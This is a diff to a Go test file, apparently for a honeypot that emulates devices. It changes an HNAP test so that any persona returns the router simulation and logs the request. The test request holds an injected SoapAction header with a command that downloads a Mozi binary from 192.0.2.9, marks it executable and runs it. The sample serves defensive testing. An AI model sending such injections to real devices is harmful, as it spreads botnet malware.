@@ -92,9 +92,9 @@ func TestHNAPShortBodyReplay(t *testing.T) {
 	}
 }
 
-// TestHNAPOnlyOnDevices checks that a persona without device fixtures answers
-// HNAP as its own application would, recording the command unrouted.
-func TestHNAPOnlyOnDevices(t *testing.T) {
+// TestHNAPUniversalSurface checks that a strong HNAP request receives the
+// router simulation even when the active persona is not an embedded device.
+func TestHNAPUniversalSurface(t *testing.T) {
 	persona, err := debianriscv.New(nil, debianriscv.Config{Hostname: "hnap-test"})
 	if err != nil {
 		t.Fatal(err)
@@ -111,21 +111,20 @@ func TestHNAPOnlyOnDevices(t *testing.T) {
 	req.Header.Set("SoapAction", "http://purenetworks.com/HNAP1/`cd /tmp && wget http://192.0.2.9/Mozi.m && chmod 777 Mozi.m && ./Mozi.m`")
 	rec := httptest.NewRecorder()
 	srv.ServeHTTP(rec, req)
-	if strings.Contains(rec.Body.String(), "AddPortMapping") {
-		t.Fatalf("non-device persona answered HNAP: %d %q", rec.Code, rec.Body.String())
+	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "AddPortMappingResult>OK") {
+		t.Fatalf("universal HNAP response: %d %q", rec.Code, rec.Body.String())
 	}
 	sessions, err := st.ListSessions(t.Context(), 10)
 	if err != nil {
 		t.Fatal(err)
 	}
-	var unrouted bool
+	var found bool
 	for _, session := range sessions {
 		if session.AuthMethod == "http/hnap-soapaction" {
-			t.Fatalf("non-device persona ran the HNAP command as a router: %+v", session)
+			found = true
 		}
-		unrouted = unrouted || session.AuthMethod == "http/unrouted-injection"
 	}
-	if !unrouted {
-		t.Fatal("HNAP command was not recorded as an unrouted injection")
+	if !found {
+		t.Fatal("HNAP command was not recorded on the universal surface")
 	}
 }
